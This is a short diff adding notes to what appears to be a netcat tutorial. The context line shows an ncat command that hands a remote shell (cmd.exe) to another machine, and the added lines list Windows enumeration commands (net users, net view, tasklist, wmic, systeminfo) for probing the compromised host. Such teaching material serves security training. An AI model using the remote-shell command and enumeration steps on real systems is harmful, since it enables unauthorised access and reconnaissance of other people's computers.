@@ -43,6 +43,26 @@ Person 1: ncat -vv X.X.X.X 8080 -e cmd.exe
 
 Person 2 should have control over Person 1's computer. 
 
+Now we can run other commands to enumerate a remote computer.
+
+net users - get the list of local users
+
+net view - enumerate other hosts
+
+net users /domain - enumerate other users on the domain
+
+tasklist - list of running processes
+
+tasklist /svc - list of services 
+
+wmic os - OS details
+
+wmic useraccount - user account details 
+
+systeminfo - detailed host information
+
+
+
 
 
 
